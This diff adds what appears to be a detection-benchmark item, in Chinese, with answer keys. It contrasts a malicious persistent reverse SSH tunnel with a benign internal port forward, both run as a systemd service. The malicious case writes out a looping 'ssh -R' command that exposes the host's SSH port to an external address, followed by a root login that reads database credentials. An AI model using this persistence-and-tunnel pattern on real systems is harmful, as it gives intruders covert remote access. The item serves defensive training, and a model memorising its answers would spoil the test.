@@ -1,0 +1,59 @@
+title: 常驻的 SSH 转发
+asks: 转发可能是正常取数也可能是给外面开门，要看方向、对端和之后谁进来了
+attack: [T1572, T1090]
+split: dev
+host: nrf-node-01
+clock: 2026-11-18 17:20
+target: {path: /usr/local/bin/keep-link.sh, type: script}
+common:
+  - {at: 60s, service: keep-link.service, did: define, runs: /bin/bash /usr/local/bin/keep-link.sh}
+  - {at: 61s, service: keep-link.service, did: enable}
+  - {at: 62s, service: keep-link.service, did: start}
+  - {at: 62s, run: '/bin/bash /usr/local/bin/keep-link.sh', as: root, id: link}
+cases:
+  a:
+    title: 把本机登录端口开给外部地址
+    answer: malicious
+    why: 脚本由业务进程启动的 shell 写入，把本机登录端口反向开放给外部地址；几分钟后有人从本机回环地址登录 root，正是从转发进来的，并读取了数据库配置。
+    key:
+      - {fact: 把本机登录端口反向开给外部, text: ['22022']}
+      - {fact: 登录后读取数据库配置, text: ['db.properties']}
+    facts:
+      - {at: -3d, run: '/usr/bin/java -jar /opt/nrf/portal/portal.jar', as: nrfweb, id: java}
+      - {at: 0s, run: "/bin/sh -c 'sudo -n tee /usr/local/bin/keep-link.sh'", as: nrfweb, id: sh, by: java}
+      - {at: 1s, file: /usr/local/bin/keep-link.sh, did: create, by: sh, sha: target}
+      - at: 15m
+        content: /usr/local/bin/keep-link.sh
+        text: |
+          #!/bin/bash
+          while true; do
+            ssh -N -R 22022:127.0.0.1:22 -o ServerAliveInterval=30 sync@203.0.113.9
+            sleep 10
+          done
+      - {at: 63s, run: 'ssh -N -R 22022:127.0.0.1:22 -o ServerAliveInterval=30 sync@203.0.113.9', as: root, id: ssh, by: link}
+      - {at: 63s, connect: '203.0.113.9:22', by: ssh}
+      - {at: 8m, login: root, from: 127.0.0.1, how: 密码, result: success}
+      - {at: 9m, run: 'cat /opt/nrf/conf/db.properties', as: root}
+  b:
+    title: 报表程序经跳板机取数
+    answer: benign
+    why: 由配置管理下发，方向是从本机连到内部跳板机取报表库，只在本机监听，使用者是报表导出程序。
+    trap: 断线自动重连的常驻转发，看着和对外开门一样，方向和对端不同。
+    key:
+      - {fact: 转发到内部报表库, text: ['15432']}
+      - {fact: 报表程序在使用它, text: ['/opt/report/bin/export']}
+    facts:
+      - {at: -10s, login: root, from: 10.20.4.6, how: 公钥, result: success}
+      - {at: 0s, run: '/usr/bin/python3 /root/.ansible/tmp/AnsiballZ_copy.py', as: root, id: ans}
+      - {at: 1s, file: /usr/local/bin/keep-link.sh, did: create, by: ans, sha: target}
+      - at: 15m
+        content: /usr/local/bin/keep-link.sh
+        text: |
+          #!/bin/bash
+          while true; do
+            ssh -N -L 127.0.0.1:15432:10.20.9.20:5432 -o ServerAliveInterval=30 report@10.20.9.5
+            sleep 10
+          done
+      - {at: 63s, run: 'ssh -N -L 127.0.0.1:15432:10.20.9.20:5432 -o ServerAliveInterval=30 report@10.20.9.5', as: root, id: ssh, by: link}
+      - {at: 63s, connect: '10.20.9.5:22', by: ssh}
+      - {at: 8m, run: '/opt/report/bin/export --dsn postgresql://127.0.0.1:15432/report --day 2026-11-17', as: report}
